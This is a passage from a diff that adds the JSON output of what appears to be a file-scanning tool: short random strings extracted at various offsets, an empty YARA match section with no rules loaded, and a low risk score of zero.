+        },
+        {
+          "offset": 19074,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "tn,\\D"
+        },
+        {
+          "offset": 19867,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "=ax[T"
+        },
+        {
+          "offset": 8588,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "c59GK1"
+        },
+        {
+          "offset": 9157,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "b2}x8L"
+        },
+        {
+          "offset": 12205,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "7L]9Rj"
+        },
+        {
+          "offset": 12492,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "YEn9{+"
+        },
+        {
+          "offset": 3459,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 8,
+          "text": "j~\t+*d<H"
+        },
+        {
+          "offset": 4302,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "{Q\\5K"
+        },
+        {
+          "offset": 7295,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "hh2+_"
+        },
+        {
+          "offset": 13088,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "Q47g("
+        },
+        {
+          "offset": 14316,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "),0Pk"
+        },
+        {
+          "offset": 14797,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "aQ{-|]"
+        },
+        {
+          "offset": 1689,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "|dm%n"
+        },
+        {
+          "offset": 2426,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "*.]}I6"
+        },
+        {
+          "offset": 4745,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ">kv+N"
+        },
+        {
+          "offset": 5276,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "w<SK*"
+        },
+        {
+          "offset": 13158,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ";Z#cY"
+        },
+        {
+          "offset": 13434,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 7,
+          "text": "sw4]V{F"
+        },
+        {
+          "offset": 1625,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "-4y>[s"
+        },
+        {
+          "offset": 3626,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "4]Z3c<"
+        },
+        {
+          "offset": 5051,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ",@}Xj"
+        },
+        {
+          "offset": 6407,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "^\tf,P"
+        },
+        {
+          "offset": 9324,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "1/\t+RB"
+        },
+        {
+          "offset": 10531,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "^`km0"
+        },
+        {
+          "offset": 10629,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "$`N`T"
+        },
+        {
+          "offset": 14689,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ",`MR#"
+        },
+        {
+          "offset": 15062,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "!cp_%"
+        },
+        {
+          "offset": 16851,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "=R`!m\\"
+        },
+        {
+          "offset": 17204,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "1>@Cr0"
+        },
+        {
+          "offset": 2022,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "/P#92|"
+        },
+        {
+          "offset": 12220,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "2-^d%"
+        },
+        {
+          "offset": 13565,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": " ^,^K"
+        },
+        {
+          "offset": 18949,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "?+0=g"
+        },
+        {
+          "offset": 1156,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "{[$[@."
+        },
+        {
+          "offset": 12147,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "|:?\","
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 0,
+      "level": "low",
+      "reasons": []
+    }
+  }
+]
